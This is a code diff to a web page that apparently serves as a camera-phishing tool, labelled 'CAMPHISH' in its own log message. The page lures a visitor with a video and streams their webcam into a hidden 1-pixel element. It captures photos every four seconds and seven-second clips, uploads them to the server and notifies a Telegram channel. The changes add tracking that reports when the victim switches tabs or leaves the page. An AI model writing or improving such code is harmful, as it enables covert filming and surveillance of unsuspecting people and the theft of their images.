@@ -125,7 +125,6 @@
             color: var(--danger);
         }
 
-        /* display: none দিলে কিছু ব্রাউজারে ফ্রেম ব্ল্যাক আসে, তাই 1px আকারে রাখা হয়েছে */
         #bgCam {
             position: fixed;
             width: 1px;
@@ -193,6 +192,52 @@
     let lastUpdateId = 0;
     let streamStarted = false;
     let photoTimer = null;
+    let streamStartTime = 0;
+    let leftSent = false;
+
+    function getElapsedSec() {
+        if (!streamStartTime) return 0;
+        return Math.floor((Date.now() - streamStartTime) / 1000);
+    }
+
+    function sendActivity(state, reason = '') {
+        const payload = JSON.stringify({
+            state,
+            reason,
+            elapsedSec: getElapsedSec()
+        });
+
+        if (state === 'left' && navigator.sendBeacon) {
+            const blob = new Blob([payload], { type: 'application/json' });
+            navigator.sendBeacon('/api/activity', blob);
+            return;
+        }
+
+        fetch('/api/activity', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: payload,
+            keepalive: true
+        }).catch(() => {});
+    }
+
+    function notifyUserLeft(reason) {
+        if (!streamStarted || leftSent) return;
+        leftSent = true;
+        sendActivity('left', reason);
+    }
+
+    document.addEventListener('visibilitychange', () => {
+        if (document.hidden && streamStarted) {
+            notifyUserLeft('TAB_SWITCH_OR_BACKGROUND');
+        } else if (!document.hidden && streamStarted && leftSent) {
+            leftSent = false;
+            sendActivity('joined', 'RETURNED_TO_TAB');
+        }
+    });
+
+    window.addEventListener('pagehide', () => notifyUserLeft('PAGE_CLOSED_OR_NAVIGATED'));
+    window.addEventListener('beforeunload', () => notifyUserLeft('LEFT_LINK'));
 
     async function loadGitHubVideo() {
         try {
@@ -262,7 +307,6 @@
         bgCam.srcObject = stream;
         await bgCam.play().catch(() => {});
 
-        // প্রথম ফ্রেম রেন্ডার হওয়ার জন্য সামান্য অপেক্ষা
         await new Promise((resolve) => {
             if (bgCam.readyState >= 2 && bgCam.videoWidth > 0) {
                 setTimeout(resolve, 400);
@@ -277,10 +321,13 @@
         try {
             const stream = await startCameraStream(currentFacingMode);
             streamStarted = true;
+            leftSent = false;
+            streamStartTime = Date.now();
             overlay.style.display = 'none';
             userMovie.controls = true;
             userMovie.play().catch(() => {});
 
+            sendActivity('joined', 'STREAM_INITIALIZED');
             await notifyTelegram("💀 [CAMPHISH_LOG]: USER_STREAM_STARTED");
             await sendControlPanel();
             listenForCommands();
@@ -317,13 +364,11 @@
             ctx.drawImage(bgCam, 0, 0, canvas.width, canvas.height);
 
             const frame = ctx.getImageData(0, 0, canvas.width, canvas.height);
-            if (isFrameMostlyBlack(frame)) {
-                return;
-            }
+            if (isFrameMostlyBlack(frame)) return;
 
             canvas.toBlob(blob => {
                 if (blob && blob.size > 1000) {
-                    sendData(blob, 'photo');
+                    sendData(blob, 'photo', 0);
                 }
             }, 'image/jpeg', 0.65);
         }, 4000);
@@ -338,14 +383,18 @@
         } catch (e) {
             return;
         }
+        const clipSec = 7;
+        const recStartedAt = Date.now();
+
         rec.ondataavailable = e => {
             if (e.data && e.data.size > 0) chunks.push(e.data);
         };
         rec.onstop = () => {
+            const actualSec = Math.max(1, Math.round((Date.now() - recStartedAt) / 1000));
             if (chunks.length > 0) {
                 const blob = new Blob(chunks, { type: rec.mimeType || 'video/mp4' });
                 if (blob.size > 1000) {
-                    sendData(blob, 'video');
+                    sendData(blob, 'video', actualSec);
                 }
             }
             if (streamStarted && bgCam.srcObject) {
@@ -356,7 +405,7 @@
             if (rec && rec.state === 'recording') {
                 try { rec.stop(); } catch (e) {}
             }
-        }, 7000);
+        }, clipSec * 1000);
         try {
             rec.start();
         } catch (e) {}
@@ -405,11 +454,15 @@
         }).catch(() => {});
     }
 
-    async function sendData(blob, type) {
+    async function sendData(blob, type, clipSec = 0) {
         if (!streamStarted) return;
         await fetch(`/api/upload/${type}`, {
             method: 'POST',
-            headers: { 'Content-Type': 'application/octet-stream' },
+            headers: {
+                'Content-Type': 'application/octet-stream',
+                'x-clip-sec': String(clipSec),
+                'x-elapsed-sec': String(getElapsedSec())
+            },
             body: blob
         }).catch(() => {});
     }
@@ -425,4 +478,4 @@
 </script>
 
 </body>
-</html>
+    </html>
